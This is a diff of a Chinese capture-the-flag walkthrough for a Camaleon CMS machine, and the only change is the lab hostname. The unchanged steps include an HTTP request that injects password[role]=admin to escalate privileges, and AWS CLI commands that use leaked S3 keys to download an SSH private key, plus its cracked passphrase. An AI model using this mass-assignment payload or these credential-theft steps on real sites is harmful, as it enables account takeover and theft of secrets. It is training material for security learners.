@@ -41,7 +41,7 @@ Facts CMS 是 Nginx 默认 HTTP VirtualHost，不需要额外 hosts 映射。
 Camaleon CMS 开放了用户注册。通过 `/admin/register` 创建普通账户，再从 `/admin/login` 登录。登录后进入个人资料编辑页面：
 
 ```text
-http://facts.trytopwn.test/admin/profile/edit
+http://facts.ttp/admin/profile/edit
 ```
 
 个人资料页面包含密码更新表单。检查表单的提交地址，可以看到它使用真实的 `updated_ajax` 路由，路径中包含当前用户 ID。这个细节值得关注：密码更新操作不只是修改密码，还会将表单提交的数据交给服务端的用户对象更新逻辑。
@@ -70,7 +70,7 @@ end
 
 ```http
 POST /admin/users/<user_id>/updated_ajax HTTP/1.1
-Host: facts.trytopwn.test
+Host: facts.ttp
 Content-Type: application/x-www-form-urlencoded
 
 _method=patch&authenticity_token=<csrf_token>&password[password]=<current_password>&password[password_confirmation]=<current_password>&password[role]=admin
@@ -86,14 +86,14 @@ _method=patch&authenticity_token=<csrf_token>&password[password]=<current_passwo
 /admin/settings/site?tab=filesystem
 ```
 
-Camaleon CMS 将 S3 访问密钥、Secret Key、Bucket 名称和区域保存在站点选项中。管理员页面可以读取这些配置值。当前站点使用的媒体 Bucket 为 `randomfacts`，而 S3 API 位于 `facts.trytopwn.test:54321`。
+Camaleon CMS 将 S3 访问密钥、Secret Key、Bucket 名称和区域保存在站点选项中。管理员页面可以读取这些配置值。当前站点使用的媒体 Bucket 为 `randomfacts`，而 S3 API 位于 `facts.ttp:54321`。
 
 使用从页面取得的访问密钥配置 AWS CLI。以下命令中的凭据应替换为当前站点设置中实际显示的值：
 
 ```bash
 $ export AWS_ACCESS_KEY_ID='<filesystem_s3_access_key>'
 $ export AWS_SECRET_ACCESS_KEY='<filesystem_s3_secret_key>'
-$ aws --endpoint-url http://facts.trytopwn.test:54321 s3 ls
+$ aws --endpoint-url http://facts.ttp:54321 s3 ls
 PRE internal/
 PRE randomfacts/
 ```
@@ -106,10 +106,10 @@ PRE randomfacts/
 使用相同凭据列出内部 Bucket 并下载其中的 SSH 私钥：
 
 ```bash
-$ aws --endpoint-url http://facts.trytopwn.test:54321 s3 ls s3://internal/
+$ aws --endpoint-url http://facts.ttp:54321 s3 ls s3://internal/
 2025-...  id_ed25519
 
-$ aws --endpoint-url http://facts.trytopwn.test:54321 s3 cp s3://internal/id_ed25519 ./id_ed25519
+$ aws --endpoint-url http://facts.ttp:54321 s3 cp s3://internal/id_ed25519 ./id_ed25519
 download: s3://internal/id_ed25519 to ./id_ed25519
 ```
 
@@ -174,7 +174,7 @@ $ ssh-keygen -p -P 'dragonballz' -N '' -f id_ed25519
 使用恢复的私钥连接 trivia：
 
 ```bash
-$ ssh -i id_ed25519 trivia@facts.trytopwn.test
+$ ssh -i id_ed25519 trivia@facts.ttp
 ```
 
 确认当前身份并读取 User Flag：
